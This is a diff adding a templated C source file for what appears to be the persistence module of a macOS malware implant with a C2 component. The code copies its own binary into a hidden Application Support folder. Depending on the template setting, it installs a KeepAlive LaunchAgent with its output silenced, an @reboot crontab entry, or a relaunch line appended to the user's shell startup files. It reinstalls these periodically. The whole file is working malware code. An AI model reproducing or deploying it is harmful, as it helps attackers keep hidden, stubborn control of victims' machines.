@@ -1,0 +1,207 @@
+#include "mod_persistence.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <pwd.h>
+#include <errno.h>
+#include <libproc.h>
+
+int mod_persistence_init(void)    { return 0; }
+void mod_persistence_cleanup(void) {}
+
+/* ── Get stable install path ─────────────────────────────────────────── */
+static char _stable[512] = {0};
+
+static int _ensure_stable(void) {
+    if (_stable[0]) return 0;
+
+    const char *home = getenv("HOME");
+    if (!home) { struct passwd *pw = getpwuid(getuid()); if (pw) home = pw->pw_dir; }
+    if (!home) return -1;
+
+    /* install to ~/Library/Application Support/com.apple.{bundle_id}/ */
+    char dir[512];
+    snprintf(dir, sizeof(dir),
+        "%s/Library/Application Support/{{ bundle_id }}", home);
+    {
+        char tmp[512]; snprintf(tmp, sizeof(tmp), "%s/Library", home); mkdir(tmp, 0755);
+        snprintf(tmp, sizeof(tmp), "%s/Library/Application Support", home); mkdir(tmp, 0755);
+        mkdir(dir, 0700);
+    }
+
+    char dest[512];
+    snprintf(dest, sizeof(dest), "%s/{{ app_name | replace(' ', '') }}", dir);
+
+    /* find our own path */
+    char self[512] = {0};
+    proc_pidpath(getpid(), self, sizeof(self));
+    if (!self[0]) return -1;
+
+    if (strcmp(self, dest) == 0) {
+        strncpy(_stable, dest, sizeof(_stable) - 1);
+        return 0;
+    }
+
+    /* copy ourselves */
+    FILE *src = fopen(self, "rb");
+    if (!src) return -1;
+    FILE *dst = fopen(dest, "wb");
+    if (!dst) { fclose(src); return -1; }
+    char cbuf[8192]; size_t nr;
+    while ((nr = fread(cbuf, 1, sizeof(cbuf), src)) > 0)
+        fwrite(cbuf, 1, nr, dst);
+    fclose(src); fclose(dst);
+    chmod(dest, 0755);
+    strncpy(_stable, dest, sizeof(_stable) - 1);
+    return 0;
+}
+
+/* ── LaunchAgent persistence ─────────────────────────────────────────── */
+{% if persistence in ["launchagent_user", "launchagent_global"] %}
+static int _persist_launchagent(void) {
+    if (_ensure_stable() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) { struct passwd *pw = getpwuid(getuid()); if (pw) home = pw->pw_dir; }
+    if (!home) return -1;
+
+    char la_dir[512], la_path[512];
+{% if persistence == "launchagent_user" %}
+    snprintf(la_dir,  sizeof(la_dir),  "%s/Library/LaunchAgents", home);
+    snprintf(la_path, sizeof(la_path),
+        "%s/Library/LaunchAgents/{{ bundle_id }}.plist", home);
+{% else %}
+    strncpy(la_dir,  "/Library/LaunchAgents", sizeof(la_dir) - 1);
+    strncpy(la_path, "/Library/LaunchAgents/{{ bundle_id }}.plist", sizeof(la_path) - 1);
+{% endif %}
+    if (mkdir(la_dir, 0755) != 0 && errno != EEXIST) {
+        char mkcmd[600];
+        snprintf(mkcmd, sizeof(mkcmd), "/bin/mkdir -p '%s' 2>/dev/null", la_dir);
+        system(mkcmd);
+    }
+
+    /* check if already installed and pointing at stable path */
+    FILE *chk = fopen(la_path, "r");
+    if (chk) {
+        char line[256]; int ok = 0;
+        while (fgets(line, sizeof(line), chk))
+            if (strstr(line, _stable)) { ok = 1; break; }
+        fclose(chk);
+        if (ok) return 0;
+    }
+
+    FILE *f = fopen(la_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+        "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\"\n"
+        "  \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+        "<plist version=\"1.0\">\n<dict>\n"
+        "  <key>Label</key><string>{{ bundle_id }}</string>\n"
+        "  <key>ProgramArguments</key><array><string>%s</string></array>\n"
+        "  <key>RunAtLoad</key><true/>\n"
+        "  <key>KeepAlive</key><true/>\n"
+        "  <key>ThrottleInterval</key><integer>30</integer>\n"
+        "  <key>StandardOutPath</key><string>/dev/null</string>\n"
+        "  <key>StandardErrorPath</key><string>/dev/null</string>\n"
+        "</dict>\n</plist>\n",
+        _stable);
+    fclose(f);
+
+    /* load it immediately */
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "launchctl load -w '%s' 2>/dev/null || "
+        "launchctl bootstrap gui/$(id -u) '%s' 2>/dev/null",
+        la_path, la_path);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+/* ── crontab persistence ─────────────────────────────────────────────── */
+{% if persistence in ["cron", "launchagent_user", "launchagent_global"] %}
+static int _persist_crontab(void) {
+    if (_ensure_stable() != 0) return -1;
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "(crontab -l 2>/dev/null | grep -v '%s'; "
+        "echo '@reboot %s') | crontab -",
+        _stable, _stable);
+    return system(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+/* ── Shell RC persistence ─────────────────────────────────────────────── */
+{% if persistence in ["zshrc", "bash_profile"] %}
+static int _persist_shell_rc(void) {
+    if (_ensure_stable() != 0) return -1;
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+    const char *rcfiles[] = {
+{% if persistence == "zshrc" %}
+        ".zshrc", ".zprofile",
+{% else %}
+        ".bash_profile", ".bashrc",
+{% endif %}
+        NULL
+    };
+    int ok = 0;
+    for (int i = 0; rcfiles[i]; i++) {
+        char path[512];
+        snprintf(path, sizeof(path), "%s/%s", home, rcfiles[i]);
+        FILE *cf = fopen(path, "r");
+        if (cf) {
+            char line[512]; int found = 0;
+            while (fgets(line, sizeof(line), cf))
+                if (strstr(line, _stable)) { found = 1; break; }
+            fclose(cf);
+            if (found) { ok++; continue; }
+        }
+        FILE *f = fopen(path, "a");
+        if (!f) continue;
+        fprintf(f, "\n(pgrep -qf '%s' 2>/dev/null || nohup '%s' >/dev/null 2>&1 &)\n",
+                _stable, _stable);
+        fclose(f);
+        ok++;
+    }
+    return ok > 0 ? 0 : -1;
+}
+{% endif %}
+
+int mod_persistence_install(void) {
+    int ok = 0;
+{% if persistence in ["launchagent_user", "launchagent_global"] %}
+    if (_persist_launchagent() == 0) ok++;
+{% endif %}
+{% if persistence == "cron" %}
+    if (_persist_crontab() == 0) ok++;
+{% endif %}
+{% if persistence in ["zshrc", "bash_profile"] %}
+    if (_persist_shell_rc() == 0) ok++;
+{% endif %}
+    return ok > 0 ? 0 : -1;
+}
+
+void mod_persistence_update_stable_path(const char *new_path) {
+    if (!new_path || !new_path[0]) return;
+    strncpy(_stable, new_path, sizeof(_stable) - 1);
+    mod_persistence_install();
+}
+
+int mod_persistence_tick(const char *host, int port) {
+    (void)host; (void)port;
+    static int tick = 0;
+    if (++tick % {{ mod.recheck_interval | default(60) }} == 0)
+        mod_persistence_install();
+    return 0;
+}
+
+int mod_persistence_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    return mod_persistence_install();
+}
